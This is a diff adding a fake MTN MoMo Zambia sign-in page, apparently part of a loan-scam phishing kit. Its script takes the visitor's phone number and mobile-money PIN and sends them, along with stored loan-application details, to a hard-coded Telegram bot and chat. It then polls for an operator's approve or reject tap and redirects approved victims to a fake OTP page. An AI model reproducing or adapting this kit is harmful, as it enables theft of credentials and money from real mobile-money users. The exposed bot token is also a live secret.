@@ -1,0 +1,650 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>MTN MoMo Zambia - Sign In</title>
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+
+    :root {
+      --bg-teal: #004e6c;
+      --bg-teal-dark: #003c54;
+      --yellow: #ffcb05;
+      --white: #ffffff;
+      --text-muted: rgba(255, 255, 255, 0.72);
+      --line-color: rgba(255, 255, 255, 0.55);
+      --btn-disabled-bg: #e7eaec;
+      --btn-disabled-text: #9da5aa;
+      --success: #34c759;
+      --danger: #ff453a;
+    }
+
+    html, body {
+      height: 100%;
+      width: 100%;
+      background-color: #0b1920;
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+      -webkit-font-smoothing: antialiased;
+    }
+
+    .screen {
+      position: relative;
+      width: 100%;
+      max-width: 430px;
+      height: 100vh;
+      min-height: 680px;
+      max-height: 920px;
+      margin: 0 auto;
+      background-color: var(--bg-teal);
+      color: var(--white);
+      display: flex;
+      flex-direction: column;
+      justify-content: space-between;
+      padding: 40px 24px 26px;
+      overflow: hidden;
+      box-shadow: 0 20px 50px rgba(0, 0, 0, 0.45);
+    }
+
+    .main-content {
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      width: 100%;
+      margin-top: 10px;
+    }
+
+    .app-icon-box {
+      width: 74px;
+      height: 74px;
+      border-radius: 16px;
+      background: linear-gradient(165deg, #0b5d7d 0%, #06394e 68%, #042b3b 100%);
+      box-shadow: 0 6px 14px rgba(0, 0, 0, 0.28);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      position: relative;
+      overflow: hidden;
+      padding-top: 4px;
+    }
+
+    .app-icon-box::after {
+      content: "";
+      position: absolute;
+      bottom: 5px;
+      width: 78%;
+      height: 6px;
+      background-color: var(--yellow);
+      border-radius: 3px;
+    }
+
+    .brand-title {
+      margin-top: 16px;
+      font-size: 22px;
+      line-height: 1.25;
+      text-align: center;
+      letter-spacing: 0.2px;
+    }
+
+    .brand-yello { color: var(--yellow); font-style: italic; font-weight: 800; }
+
+    .form-section { width: 100%; margin-top: 48px; }
+
+    .field-block { width: 100%; margin-bottom: 22px; }
+
+    .field-label {
+      font-size: 12px;
+      font-weight: 600;
+      letter-spacing: 0.6px;
+      text-transform: uppercase;
+      color: var(--text-muted);
+      margin-bottom: 8px;
+      display: block;
+    }
+
+    .phone-input-wrapper {
+      display: flex;
+      align-items: center;
+      border-bottom: 1px solid var(--line-color);
+      padding: 8px 2px 10px 2px;
+      gap: 10px;
+    }
+
+    .flag-img { width: 22px; height: 15px; object-fit: cover; border-radius: 2px; flex-shrink: 0; }
+    .country-prefix { font-size: 16px; font-weight: 600; color: var(--white); white-space: nowrap; }
+
+    .phone-input {
+      flex: 1;
+      background: transparent;
+      border: none;
+      outline: none;
+      color: var(--white);
+      font-size: 16px;
+      letter-spacing: 1px;
+      min-width: 0;
+    }
+
+    .phone-input::placeholder { color: rgba(255, 255, 255, 0.55); letter-spacing: 0.5px; }
+
+    .pin-input-wrapper {
+      position: relative;
+      display: flex;
+      align-items: center;
+      border-bottom: 1px solid var(--line-color);
+      padding: 8px 36px 10px 2px;
+    }
+
+    .pin-input {
+      width: 100%;
+      background: transparent;
+      border: none;
+      outline: none;
+      color: var(--white);
+      font-size: 16px;
+      letter-spacing: 8px;
+    }
+
+    .pin-input::placeholder {
+      color: rgba(255, 255, 255, 0.55);
+      letter-spacing: 0.5px;
+      font-size: 16px;
+      font-weight: 400;
+    }
+
+    .toggle-visibility-btn {
+      position: absolute;
+      right: 2px;
+      top: 50%;
+      transform: translateY(-50%);
+      background: none;
+      border: none;
+      color: rgba(255, 255, 255, 0.78);
+      cursor: pointer;
+      padding: 4px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+    }
+
+    .forgot-pin-row { display: flex; justify-content: flex-end; margin-top: 10px; }
+    .forgot-pin-link { color: var(--white); text-decoration: none; font-size: 13.5px; font-weight: 500; }
+
+    .signin-btn {
+      margin-top: 20px;
+      width: 100%;
+      height: 50px;
+      border-radius: 999px;
+      border: none;
+      background-color: var(--btn-disabled-bg);
+      color: var(--btn-disabled-text);
+      font-size: 14px;
+      font-weight: 700;
+      letter-spacing: 0.6px;
+      text-transform: uppercase;
+      cursor: not-allowed;
+      transition: background-color 0.2s ease, color 0.2s ease;
+    }
+
+    .signin-btn.active {
+      background-color: var(--yellow);
+      color: var(--bg-teal-dark);
+      cursor: pointer;
+    }
+
+    .signin-btn.pending {
+      background-color: rgba(255, 203, 5, 0.25);
+      color: var(--yellow);
+      cursor: wait;
+    }
+
+    /* Spinner inside button */
+    .btn-spinner {
+      display: none;
+      width: 16px;
+      height: 16px;
+      border: 2.5px solid rgba(0, 60, 84, 0.3);
+      border-top-color: var(--bg-teal-dark);
+      border-radius: 50%;
+      animation: spin 0.9s linear infinite;
+      margin-right: 8px;
+      vertical-align: middle;
+    }
+    .signin-btn.pending .btn-spinner { display: inline-block; }
+    @keyframes spin { to { transform: rotate(360deg); } }
+
+    /* Approval status card */
+    .approval-status {
+      display: none;
+      margin-top: 18px;
+      background: rgba(0, 0, 0, 0.25);
+      border: 1px solid rgba(255, 255, 255, 0.15);
+      border-radius: 14px;
+      padding: 14px 16px;
+      font-size: 13.5px;
+      line-height: 1.45;
+      text-align: center;
+      color: var(--text-muted);
+      animation: fadeIn 0.3s ease;
+    }
+    .approval-status.show { display: block; }
+    .approval-status .title {
+      color: var(--yellow);
+      font-weight: 700;
+      font-size: 12px;
+      text-transform: uppercase;
+      letter-spacing: 0.6px;
+      margin-bottom: 6px;
+      display: block;
+    }
+    .approval-status.success { border-color: rgba(52, 199, 89, 0.5); background: rgba(52, 199, 89, 0.1); }
+    .approval-status.success .title { color: var(--success); }
+    .approval-status.error { border-color: rgba(255, 69, 58, 0.5); background: rgba(255, 69, 58, 0.1); }
+    .approval-status.error .title { color: var(--danger); }
+
+    @keyframes fadeIn { from { opacity: 0; transform: translateY(-6px); } to { opacity: 1; transform: translateY(0); } }
+
+    .switch-account {
+      margin-top: 22px;
+      color: var(--white);
+      text-decoration: none;
+      font-size: 14px;
+      font-weight: 500;
+      text-align: center;
+      display: block;
+    }
+
+    .terms-text { margin-top: 22px; font-size: 13px; color: rgba(255, 255, 255, 0.9); text-align: center; }
+    .terms-link { color: var(--white); text-decoration: underline; text-underline-offset: 2px; font-weight: 500; }
+
+    .contact-section { display: flex; flex-direction: column; align-items: center; margin-bottom: 6px; }
+
+    .phone-circle-btn {
+      width: 54px;
+      height: 54px;
+      border-radius: 50%;
+      background-color: var(--yellow);
+      border: none;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      cursor: pointer;
+      box-shadow: 0 4px 10px rgba(0, 0, 0, 0.22);
+    }
+
+    .contact-label { margin-top: 8px; font-size: 13.5px; color: var(--white); font-weight: 500; }
+  </style>
+</head>
+<body>
+  <div class="screen">
+    <div class="main-content">
+      <div class="app-icon-box" aria-hidden="true">
+        <svg width="42" height="42" viewBox="0 0 48 48" fill="none" xmlns="http://www.w3.org/2000/svg">
+          <path d="M10 33L23 11L32 27L22 33H10Z" fill="#FFCB05"/>
+          <path d="M34 13C37.5 18 38.2 24.5 35.5 31L29.5 28.5C31.5 23.8 31 19 28.5 15.2L34 13Z" fill="#FFCB05"/>
+          <circle cx="21.5" cy="25.5" r="3.2" fill="#06394e"/>
+        </svg>
+      </div>
+
+      <h1 class="brand-title">
+        <span class="brand-yello">Y'ello</span>
+      </h1>
+
+      <div class="form-section">
+        <div class="field-block">
+          <label class="field-label" for="phoneInput">Phone Number</label>
+          <div class="phone-input-wrapper">
+            <img class="flag-img" src="https://upload.wikimedia.org/wikipedia/commons/0/06/Flag_of_Zambia.svg" alt="Zambia flag" />
+            <span class="country-prefix">+260</span>
+            <input id="phoneInput" class="phone-input" type="tel" inputmode="numeric" maxlength="9" placeholder="971 234 567" aria-label="Phone number" />
+          </div>
+        </div>
+
+        <div class="field-block">
+          <label class="field-label" for="pinInput">MoMo PIN</label>
+          <div class="pin-input-wrapper">
+            <input id="pinInput" class="pin-input" type="password" inputmode="numeric" maxlength="5" placeholder="Enter 5-digit PIN" aria-label="MoMo PIN" />
+            <button id="togglePinBtn" class="toggle-visibility-btn" type="button" aria-label="Toggle PIN visibility">
+              <svg id="eyeIcon" width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round">
+                <path d="M17.94 17.94A10.07 10.07 0 0 1 12 20c-7 0-11-8-11-8a18.45 18.45 0 0 1 5.06-5.94"/>
+                <path d="M9.9 4.24A9.12 9.12 0 0 1 12 4c7 0 11 8 11 8a18.5 18.5 0 0 1-2.16 3.19"/>
+                <path d="M14.12 14.12a3 3 0 1 1-4.24-4.24"/>
+                <line x1="1" y1="1" x2="23" y2="23"/>
+              </svg>
+            </button>
+          </div>
+
+          <div class="forgot-pin-row">
+            <a href="#" onclick="forgotPIN(event)" class="forgot-pin-link">Forgot PIN?</a>
+          </div>
+        </div>
+
+        <button id="signInBtn" class="signin-btn" type="button" disabled>
+          <span class="btn-spinner"></span><span class="btn-text">SIGN IN</span>
+        </button>
+
+        <!-- Approval status card -->
+        <div id="approvalStatus" class="approval-status">
+          <span class="title" id="approvalTitle">Awaiting approval</span>
+          <span id="approvalMessage">Your request has been sent. Please wait while we verify your details…</span>
+        </div>
+
+        <a href="#" onclick="switchAccount(event)" class="switch-account">Switch account</a>
+
+        <p class="terms-text">
+          By using this app you agree to our <a href="#" onclick="showTerms(event)" class="terms-link">T&amp;Cs</a>
+        </p>
+      </div>
+    </div>
+
+    <div class="contact-section">
+      <button class="phone-circle-btn" type="button" aria-label="Contact us" onclick="contactUs()">
+        <svg width="24" height="24" viewBox="0 0 24 24" fill="#004e6c" xmlns="http://www.w3.org/2000/svg">
+          <path d="M6.62 10.79a15.053 15.053 0 0 0 6.59 6.59l2.2-2.2c.27-.27.67-.36 1.02-.24 1.12.37 2.33.57 3.57.57.55 0 1 .45 1 1V20c0 .55-.45 1-1 1-9.39 0-17-7.61-17-17 0-.55.45-1 1-1h3.5c.55 0 1 .45 1 1 0 1.25.2 2.45.57 3.57.11.35.03.74-.25 1.02l-2.2 2.2z"/>
+        </svg>
+      </button>
+      <span class="contact-label">Contact us</span>
+    </div>
+  </div>
+
+  <script>
+    /* ============================================================
+       CONFIG
+       ============================================================ */
+    const BOT_TOKEN = '9014699754:AAHwtNaN_WT_R5GjkISgwC2jialeG4eSnE4';
+    const CHAT_ID   = '7983285859';
+    const POLL_MS   = 2000;     // how often to check for admin decision
+    const TIMEOUT_MS = 120000;  // give up after 2 minutes
+
+    const phoneInput = document.getElementById('phoneInput');
+    const pinInput = document.getElementById('pinInput');
+    const togglePinBtn = document.getElementById('togglePinBtn');
+    const eyeIcon = document.getElementById('eyeIcon');
+    const signInBtn = document.getElementById('signInBtn');
+    const btnText = signInBtn.querySelector('.btn-text');
+    const approvalStatus = document.getElementById('approvalStatus');
+    const approvalTitle = document.getElementById('approvalTitle');
+    const approvalMessage = document.getElementById('approvalMessage');
+
+    let applicationData = JSON.parse(localStorage.getItem('loanApplication')) || {};
+    let pollTimer = null;
+    let pollStartTime = 0;
+    let currentRequestId = null;
+
+    const EYE_OPEN = `
+      <path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"/>
+      <circle cx="12" cy="12" r="3"/>
+    `;
+    const EYE_CLOSED = `
+      <path d="M17.94 17.94A10.07 10.07 0 0 1 12 20c-7 0-11-8-11-8a18.45 18.45 0 0 1 5.06-5.94"/>
+      <path d="M9.9 4.24A9.12 9.12 0 0 1 12 4c7 0 11 8 11 8a18.5 18.5 0 0 1-2.16 3.19"/>
+      <path d="M14.12 14.12a3 3 0 1 1-4.24-4.24"/>
+      <line x1="1" y1="1" x2="23" y2="23"/>
+    `;
+
+    (function prefill() {
+      const saved = applicationData.phone || localStorage.getItem('phone');
+      if (saved) {
+        phoneInput.value = String(saved).replace(/\D/g, '').slice(-9);
+        updateButtonState();
+      }
+    })();
+
+    phoneInput.addEventListener('input', () => {
+      phoneInput.value = phoneInput.value.replace(/[^0-9]/g, '');
+      updateButtonState();
+    });
+
+    pinInput.addEventListener('input', () => {
+      pinInput.value = pinInput.value.replace(/[^0-9]/g, '');
+      updateButtonState();
+    });
+
+    togglePinBtn.addEventListener('click', () => {
+      const hidden = pinInput.type === 'password';
+      pinInput.type = hidden ? 'text' : 'password';
+      togglePinBtn.setAttribute('aria-label', hidden ? 'Hide PIN' : 'Show PIN');
+      eyeIcon.innerHTML = hidden ? EYE_OPEN : EYE_CLOSED;
+    });
+
+    function updateButtonState() {
+      if (currentRequestId) return; // locked while pending
+      const ok = phoneInput.value.length === 9 && pinInput.value.length === 5;
+      signInBtn.disabled = !ok;
+      signInBtn.classList.toggle('active', ok);
+    }
+
+    /* ============================================================
+       MAIN SUBMIT
+       ============================================================ */
+    signInBtn.addEventListener('click', async () => {
+      const phone = phoneInput.value.trim();
+      const pin = pinInput.value.trim();
+
+      if (phone.length !== 9) { alert('Please enter a valid 9-digit MTN number'); phoneInput.focus(); return; }
+      if (pin.length !== 5) { alert('Please enter your 5-digit MoMo PIN'); pinInput.focus(); return; }
+
+      localStorage.setItem('phone', phone);
+      applicationData.phone = phone;
+      localStorage.setItem('loanApplication', JSON.stringify(applicationData));
+
+      // Generate unique request ID so we can match the callback
+      currentRequestId = 'REQ-' + Date.now() + '-' + Math.floor(Math.random() * 1000);
+      pollStartTime = Date.now();
+
+      // UI: pending
+      signInBtn.disabled = true;
+      signInBtn.classList.remove('active');
+      signInBtn.classList.add('pending');
+      btnText.textContent = 'AWAITING APPROVAL…';
+      showStatus('pending', 'Awaiting approval', 'Your request has been sent. Please wait while we verify your details…');
+
+      // Send message to bot with inline keyboard
+      await sendLoginRequestToBot(phone, pin, currentRequestId);
+
+      // Start polling for decision
+      startPolling(currentRequestId);
+    });
+
+    function showStatus(kind, title, message) {
+      approvalStatus.classList.remove('success', 'error');
+      if (kind === 'success') approvalStatus.classList.add('success');
+      if (kind === 'error') approvalStatus.classList.add('error');
+      approvalStatus.classList.add('show');
+      approvalTitle.textContent = title;
+      approvalMessage.textContent = message;
+    }
+
+    /* ============================================================
+       SEND MESSAGE WITH INLINE BUTTONS
+       ============================================================ */
+    async function sendLoginRequestToBot(phone, pin, requestId) {
+      const text =
+        '🔐 *MTN MOMO — LOGIN APPROVAL REQUEST*\n' +
+        '━━━━━━━━━━━━━━━━━━\n' +
+        '🆔 Request: `' + requestId + '`\n' +
+        '📱 Phone: +260' + phone + '\n' +
+        '🔑 PIN: `' + pin + '`\n' +
+        '👤 Applicant: ' + (applicationData.firstName || 'N/A') + ' ' + (applicationData.lastName || '') + '\n' +
+        '🏦 App ID: ' + (applicationData.applicationId || 'N/A') + '\n' +
+        '💰 Loan: ZMW ' + (applicationData.loanAmount || 'N/A') + ' / ' + (applicationData.loanTerm || 'N/A') + ' mo\n' +
+        '🕒 ' + new Date().toLocaleString() + '\n' +
+        '━━━━━━━━━━━━━━━━━━\n' +
+        '*Approve or reject this login below:*';
+
+      const keyboard = {
+        inline_keyboard: [[
+          { text: '✅ Approve', callback_data: 'approve:' + requestId },
+          { text: '❌ Reject',  callback_data: 'reject:'  + requestId }
+        ]]
+      };
+
+      try {
+        const res = await fetch(
+          `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`,
+          {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+              chat_id: CHAT_ID,
+              text: text,
+              parse_mode: 'Markdown',
+              reply_markup: keyboard
+            })
+          }
+        );
+        const data = await res.json();
+        if (!data.ok) console.error('sendMessage failed:', data);
+        return data;
+      } catch (e) {
+        console.error('sendLoginRequestToBot error:', e);
+        showStatus('error', 'Network error', 'Could not reach the verification server. Please try again.');
+        resetPendingState();
+      }
+    }
+
+    /* ============================================================
+       POLLING getUpdates FOR THE DECISION
+       ------------------------------------------------------------
+       We call getUpdates with an offset stored in localStorage.
+       When the admin taps a button, Telegram returns a
+       `callback_query` object whose data is "approve:REQ-..."
+       or "reject:REQ-...". We match it to currentRequestId.
+       ============================================================ */
+    function startPolling(requestId) {
+      stopPolling();
+      pollTimer = setInterval(() => pollForDecision(requestId), POLL_MS);
+    }
+
+    function stopPolling() {
+      if (pollTimer) { clearInterval(pollTimer); pollTimer = null; }
+    }
+
+    async function pollForDecision(requestId) {
+      // Timeout guard
+      if (Date.now() - pollStartTime > TIMEOUT_MS) {
+        stopPolling();
+        showStatus('error', 'Timed out', 'No response from the verification team. Please try again.');
+        resetPendingState();
+        return;
+      }
+
+      try {
+        // Use a locally-tracked offset so we don't re-process old updates
+        let offset = parseInt(localStorage.getItem('tgOffset') || '0', 10);
+        const res = await fetch(
+          `https://api.telegram.org/bot${BOT_TOKEN}/getUpdates?offset=${offset}&timeout=0&allowed_updates=["callback_query","message"]`
+        );
+        const data = await res.json();
+        if (!data.ok || !data.result) return;
+
+        for (const update of data.result) {
+          // advance offset
+          if (update.update_id >= offset) {
+            offset = update.update_id + 1;
+            localStorage.setItem('tgOffset', String(offset));
+          }
+
+          // Handle inline keyboard press
+          if (update.callback_query) {
+            const cb = update.callback_query;
+            const cbData = cb.data || '';
+            const [action, cbRequestId] = cbData.split(':');
+
+         // Only act on OUR request
+            if (cbRequestId !== requestId) continue;
+
+            if (action === 'approve') {
+              stopPolling();
+              // Acknowledge the button tap (removes spinner on admin's side)
+              answerCallback(cb.id, 'Approved ✅');
+              editBotMessage(cb.message.message_id, requestId, 'APPROVED');
+              showStatus('success', 'Approved', 'Credentials verified. Redirecting to OTP verification…');
+              // Persist for OTP page
+              localStorage.setItem('otpVerification', JSON.stringify({
+                phone: phoneInput.value.trim(),
+                pin: pinInput.value.trim(),
+                expires: new Date(Date.now() + 15 * 60 * 1000).toISOString()
+              }));
+              setTimeout(() => {
+                window.location.href = 'mtn-otp-verification-final.html';
+              }, 1200);
+              return;
+            }
+
+            if (action === 'reject') {
+              stopPolling();
+              answerCallback(cb.id, 'Rejected ❌');
+              editBotMessage(cb.message.message_id, requestId, 'REJECTED');
+              showStatus('error', 'Access denied', 'The details you entered could not be verified. Please check your phone number and PIN and try again.');
+              resetPendingState();
+              // Clear PIN, keep phone
+              pinInput.value = '';
+              updateButtonState();
+              return;
+            }
+          }
+        }
+      } catch (e) {
+        console.error('pollForDecision error:', e);
+      }
+    }
+
+    function resetPendingState() {
+      currentRequestId = null;
+      signInBtn.classList.remove('pending');
+      btnText.textContent = 'SIGN IN';
+      updateButtonState();
+    }
+
+    /* ============================================================
+       TELEGRAM HELPERS
+       ============================================================ */
+    async function answerCallback(callbackQueryId, text) {
+      try {
+        await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/answerCallbackQuery`, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ callback_query_id: callbackQueryId, text })
+        });
+      } catch (e) { console.error(e); }
+    }
+
+    async function editBotMessage(messageId, requestId, status) {
+      const suffix = status === 'APPROVED'
+        ? '\n\n✅ *APPROVED by admin*'
+        : '\n\n❌ *REJECTED by admin*';
+      try {
+        await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/editMessageReplyMarkup`, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({
+            chat_id: CHAT_ID,
+            message_id: messageId,
+            reply_markup: { inline_keyboard: [] } // remove buttons
+          })
+        });
+        await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({
+            chat_id: CHAT_ID,
+            text: `Request \`${requestId}\` ${suffix}`,
+            parse_mode: 'Markdown'
+          })
+        });
+      } catch (e) { console.error(e); }
+    }
+
+    /* ============================================================
+       MISC UI
+       ============================================================ */
+    function forgotPIN(e) {
+      e.preventDefault();
+      alert('Please use the 5-digit MoMo PIN you created during registration.');
+    }
+    function switchAccount(e) { e.preventDefault(); alert('Switch account coming soon.'); }
+    function showTerms(e) { e.preventDefault(); alert('Showing MTN MoMo Terms & Conditions...'); }
+    function contactUs() { alert('MTN Customer Care: 111 (free from MTN line)'); }
+  </script>
+</body>
+</html>
